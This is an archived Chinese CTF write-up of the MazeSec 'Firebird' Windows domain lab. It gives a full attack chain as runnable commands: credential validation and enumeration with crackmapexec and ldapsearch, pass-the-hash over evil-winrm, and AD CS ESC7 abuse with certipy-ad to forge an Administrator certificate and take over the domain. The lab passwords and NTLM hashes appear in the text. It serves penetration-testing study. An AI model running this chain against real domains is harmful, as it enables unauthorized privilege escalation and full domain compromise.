@@ -1,0 +1,293 @@
+---
+title: MazeSec Firebird
+author: the0n3
+blog_name: the0n3
+blog_url: https://the0n3.top/
+source_url: https://the0n3.top/posts/maze-firebird
+published_at: '2027-01-02'
+archived_at: '2027-01-02'
+category: 10-ctf-writeups
+tags:
+- 域渗透
+summary: MazeSec Firebird 靶机 Writeup：AD CS ESC7 利用、LDAP 属性信息泄露、NTLM 哈希传递、PKINIT 域认证。选手从给定的普通域用户 ll104567 凭证出发，通过 LDAP 协议精细化枚举发现
+  111 用户的 info 字段泄露数据库服务账号密码，利用该凭证访问受保护的 DB...
+license: 版权归原作者所有
+content_hash: sha256:79449ba0ff1d35e0141b6a686364fa43272728f0de3c55f5f7e6d6066542ea84
+---
+
+> **原文标题**：MazeSec Firebird
+> **作者 / 博客**：the0n3（[the0n3](https://the0n3.top/)）
+> **原文链接**：<https://the0n3.top/posts/maze-firebird>
+> **发布日期**：2027-01-02 ｜ **归档日期**：2027-01-02
+> **版权声明**：本文归档仅用于网络安全技术学习与防原链接失效备份，版权归原作者所有。如原作者不希望被收录，请提交 Issue，我们将第一时间移除。
+
+---
+
+发布于: 2026-07-22 15:16
+· 更新于: 2026-11-23 19:58
+
+## 靶机信息
+
+靶机名称： Firebird
+靶机作者：kaada
+靶机类型：Windows
+来源：MazeSec/QQ公开群 321948805
+官网：<https://maze-sec.com/>
+
+**关键词**：AD CS ESC7 利用、LDAP 属性信息泄露、NTLM 哈希传递、PKINIT 域认证
+
+**摘要**：本文记录了 MazeSec Firebird Windows 域靶机的完整渗透过程。选手从给定的普通域用户 ll104567 凭证出发，通过 LDAP 协议精细化枚举发现 111 用户的 info 字段泄露数据库服务账号密码，利用该凭证访问受保护的 DB_Vault 共享目录，获取 sublarge 用户的 NTLM 哈希；通过哈希传递（PTH）结合 WinRM 服务获取 sublarge 的交互式权限，枚举 AD CS 配置后发现该用户对证书颁发机构拥有 ESC7 类高危管理权限，可通过「添加 CA Officer → 启用 SubCA 模板 → 提交域管身份证书请求 → 强制签发被拒请求」的利用链，绕过模板注册限制签发域管理员有效证书；最终借助 PKINIT 认证获取域管 NTLM 哈希，完成域控接管。该靶机重点考察域内 LDAP 属性信息泄露排查、AD CS 权限配置缺陷（ESC7）利用、PKI 信任链滥用等域渗透核心技能，还原了企业 AD 环境中非漏洞类权限提升的典型攻击路径。
+
+## 攻击链复盘
+
+```
+1. ll104567:Pass_123456!                    → 普通域用户
+2. LDAP info 字段泄露                        → 111:Ldap_P@ssw0rd_2026!
+3. 111 访问 DB_Vault                         → db_config.ini
+4. db_config.ini 泄露                        → sublarge 的 NTLM Hash
+5. sublarge PTH + WinRM 登录                 → 普通域用户，无特权
+6. Certipy 枚举 AD CS                        → ESC7（CA 危险权限）+ SubCA 模板
+7. ESC7 攻击链                               → Administrator.pfx
+8. PKINIT 认证                               → Administrator NTLM Hash
+9. 域控接管                                  → 完全控制 firebird.local
+```
+
+## 信息收集
+
+arp-scan 扫描局域网内存活主机，发现目标主机 IP 地址为192.168.56.140
+
+![](./images/01.webp)
+
+扫描端口
+
+![](./images/02.webp)
+
+通过下面服务可以分析出这是一台域控主机
+
+```
+- DNS(53)、Kerberos(88)、LDAP(389/636)、Global Catalog(3268/3269)、ADWS(9389)
+- SMB(445)、NetBIOS(139)
+- RPC(135/593) + 大量 49xxx 动态端口
+- WinRM(5985)
+```
+
+## 域信息收集
+
+通过作者给出的初始凭证`ll104567:Pass_123456!`，进行域信息收集
+
+验证凭证
+
+```bash
+crackmapexec smb 192.168.56.140 -u ll104567 -p Pass_123456!
+```
+
+凭证有效，域名为 firebird.local
+
+![](./images/03.webp)
+
+枚举域用户
+
+```bash
+crackmapexec smb 192.168.56.140 -u ll104567 -p 'Pass_123456!' -d firebird.local --users
+```
+
+存在用户111、sublarge、ll104567、Administrator
+
+![](./images/04.webp)
+
+获取密码策略，通过账号锁定阈值为0、密码复杂度没有要求，爆破口令不失为好的选择
+
+```bash
+crackmapexec smb 192.168.56.140 -u ll104567 -p 'Pass_123456!' -d firebird.local --pass-pol
+```
+
+![](./images/05.webp)
+
+枚举smb共享，无权限访问DB_Vault
+
+```bash
+crackmapexec smb 192.168.56.140 -u ll104567 -p 'Pass_123456!' -d firebird.local --shares
+```
+
+![](./images/06.webp)
+
+## LDAP 信息泄露
+
+CME（CrackMapExec）smb模块枚举域信息有限，使用 LDAP 协议做精细化枚举
+
+```bash
+nxc ldap 192.168.56.140 -u ll104567 -p 'Pass_123456!' -d firebird.local --users
+```
+
+111用户描述信息'Service Account for DB Backup Validation.'，与smb共享DB_Vault相关
+
+![](./images/07.webp)
+
+ldapsearch 深度枚举111用户，info字段发现密码为`Ldap_P@ssw0rd_2026!`
+
+```bash
+ldapsearch -LLL -x -H ldap://192.168.56.140 -D "ll104567@firebird.local" -w 'Pass_123456!' -b "DC=firebird,DC=local" "(sAMAccountName=111)" "*"
+```
+
+![](./images/08.webp)
+
+验证
+
+```bash
+crackmapexec smb 192.168.56.140 -u 111 -p 'Ldap_P@ssw0rd_2026!'
+```
+
+![](./images/09.webp)
+
+## 访问 DB_Vault 泄露 NTLM Hash
+
+使用 111 用户访问 DB_Vault，发现 db_config.ini 文件
+
+```bash
+smbclient //192.168.56.140/DB_Vault -U '111%Ldap_P@ssw0rd_2026!'
+```
+
+获取到 db_config.ini 文件，里面有 sublarge 用户的 NTLM Hash
+
+![](./images/10.webp)
+
+验证NTLM hash有效性
+
+```bash
+crackmapexec smb 192.168.56.140 -u sublarge -H 2d9b24ded78750921eecd7dfea8d54ae
+```
+
+![](./images/11.webp)
+
+## PTH + WinRM 登录
+
+现在有了ll104567、111、sublarge三个用户的凭证，尝试使用 WinRM 登录，仅sublarge可以正常登录，说明sublarge在`remote management`组中
+
+```bash
+evil-winrm -i 192.168.56.140 -u sublarge@firebird.local -H 2d9b24ded78750921eecd7dfea8d54ae
+```
+
+![](./images/12.webp)
+
+![](./images/13.webp)
+
+sublarge在`remote management`、`FIREBIRD_DOM\CertManagers_Group`组中，CertManagers_Group 的存在提示目标域启用了 AD CS 服务，且该组很可能被赋予了证书管理相关 ACL
+
+## AD CS 枚举与 ESC7 发现
+
+> Active Directory Certificate Services（AD CS）​ 是 Windows Server 提供的 PKI 实现，负责在域内颁发和管理数字证书，用于身份认证、加密与签名。由于证书可直接用于 Kerberos PKINIT 认证，且企业部署中常存在模板配置不当、CA 权限过大等问题，AD CS 已成为 AD 环境中一类重要的非漏洞型提权攻击面（典型如 ESC1–ESC8）。核心逻辑：如果能骗 CA 给你发一张“身份是域管”的有效证书，那你就能用这张证书通过 Kerberos PKINIT 认证成域管，拿到 TGT 甚至 NTLM Hash，而不需要域管密码。
+
+使用 `certipy-ad find` 以 `sublarge` 的身份枚举 AD CS 配置：
+
+```bash
+certipy-ad find -u sublarge@firebird.local -hashes :2d9b24ded78750921eecd7dfea8d54ae -dc-ip 192.168.56.140
+```
+
+域控上存在 1 个证书颁发机构：firebird-FIREBIRD-CA
+
+![](./images/14.webp)
+
+CA firebird-FIREBIRD-CA 的 ACL 配置存在 ESC7 风险——当前用户 sublarge 对 CA 具备 ManageCA 类高危权限，可操纵证书模板与签发流程；
+
+内置 SubCA 模板虽仅限 Domain Admins 注册，但结合 ESC7 的“拒绝后强制签发”机制，可绕过模板 Enrollment Rights 限制，可用于签发下级 CA 证书，在 AD CS 信任链中具备等效于域管的认证能力，因此可被滥用于 PKINIT 域提权。
+
+![](./images/15.webp)
+
+![](./images/16.webp)
+
+## ESC7 利用：SubCA 模板滥用
+
+基于前文发现的 ESC7 风险，sublarge 对 CA firebird-FIREBIRD-CA 拥有 ManageCA 权限。这意味着即便 SubCA 模板仅允许 Domain Admins 注册，sublarge 仍可绕过该限制，完成“请求 → 拒绝 → 强制签发”的攻击链。
+
+整个利用流程分为五个阶段：添加 CA Officer → 启用 SubCA 模板 → 提交域管证书请求 → 强制签发 → PKINIT 认证提权。
+
+### 添加 CA Officer（获取 ManageCertificates 权限）
+
+虽然 sublarge 已有 ManageCA，但为了能够签发被拒绝的请求，还需显式将自己添加为 CA Officer（即获得 ManageCertificates 权限）
+
+```bash
+certipy-ad ca -u sublarge@firebird.local -hashes :2d9b24ded78750921eecd7dfea8d54ae \
+  -dc-ip 192.168.56.140 -ca firebird-FIREBIRD-CA -add-officer sublarge
+```
+
+![](./images/17.webp)
+
+原理：ManageCA 允许管理 CA 配置（如启用模板），而 ManageCertificates 允许批准/拒绝证书请求。ESC7 的完整利用通常需要两者兼备，因此首先通过 -add-officer 将自身加入 CA Officer 列表。
+
+### 启用 SubCA 模板
+
+默认情况下，SubCA 模板处于禁用状态。使用 ManageCA 权限启用该模板：
+
+```bash
+certipy-ad ca -u sublarge@firebird.local -hashes :2d9b24ded78750921eecd7dfea8d54ae \
+  -dc-ip 192.168.56.140 -ca firebird-FIREBIRD-CA -enable-template SubCA
+```
+
+![](./images/18.webp)
+
+原理：SubCA（下级 CA）模板在 AD CS 信任链中具有极高权限，可被用于签发任意身份的证书。由于其危险性，默认不启用。ESC7 允许低权限用户启用该模板，从而为后续伪造域管证书创造条件。
+
+### 以 Administrator 身份提交 SubCA 证书请求
+
+使用 certipy-ad req 以 Administrator 的 UPN 提交证书请求。由于 sublarge 不在 Enrollment Rights 中，该请求会被 CA 拒绝（Pending/Denied），但仍会生成唯一的 Request ID：
+
+```bash
+certipy-ad req -u sublarge@firebird.local -hashes :2d9b24ded78750921eecd7dfea8d54ae \
+  -dc-ip 192.168.56.140 -ca firebird-FIREBIRD-CA \
+  -template SubCA -upn Administrator@firebird.local
+```
+
+![](./images/19.webp)
+
+- -upn Administrator@firebird.local：指定证书绑定的身份为域管
+- 命令执行后会返回 Request ID is X，该 ID 是后续强制签发的关键
+- 此时证书尚未生效，因为 CA 拒绝了该请求
+
+### 强制签发被拒的证书请求
+
+利用此前获得的 ManageCertificates 权限，强行签发第 3 步中被拒绝的请求：
+
+```bash
+certipy-ad ca -u sublarge@firebird.local -hashes :2d9b24ded78750921eecd7dfea8d54ae \
+  -dc-ip 192.168.56.140 -ca firebird-FIREBIRD-CA -issue-request 4
+```
+
+![](./images/20.webp)
+
+ESC7 核心步骤：​正常流程中，被拒绝的请求需要域管手动批准。但在 ESC7 场景下，sublarge 既是“申请者”，又是“审批者”，因此可以自行批准自己的恶意请求，绕过模板的 Enrollment Rights 限制。
+
+### 取回证书并进行 PKINIT 认证
+
+请求被签发后，使用相同的 Request ID 取回证书，并通过 PKINIT 进行 Kerberos 认证，直接获取 Administrator 的 NTLM Hash：
+
+```bash
+# 取回证书
+certipy-ad req -u sublarge@firebird.local -hashes :2d9b24ded78750921eecd7dfea8d54ae \
+  -dc-ip 192.168.56.140 -ca firebird-FIREBIRD-CA -retrieve 4
+
+# PKINIT 认证
+certipy-ad auth -pfx administrator.pfx -dc-ip 192.168.56.140
+```
+
+![](./images/21.webp)
+
+- administrator.pfx 是一个有效的域管证书
+- certipy-ad auth 利用该证书完成 PKINIT 认证，成功获取 TGT，并自动导出 Administrator 的 NTLM Hash
+
+### 域控接管
+
+使用获取的 NTLM Hash 通过 WinRM 登录域控，验证权限：
+
+```bash
+evil-winrm -i 192.168.56.140 -u Administrator -H 9fbb1566fa1ff2c13c56255d7e360635
+```
+
+![](./images/22.webp)
+
+分类:
+[MazeSec](/categories/MazeSec/)
+[Windows](/categories/Windows/)
+标签:
+[#域渗透](/tags/%E5%9F%9F%E6%B8%97%E9%80%8F/)
+
+推荐阅读
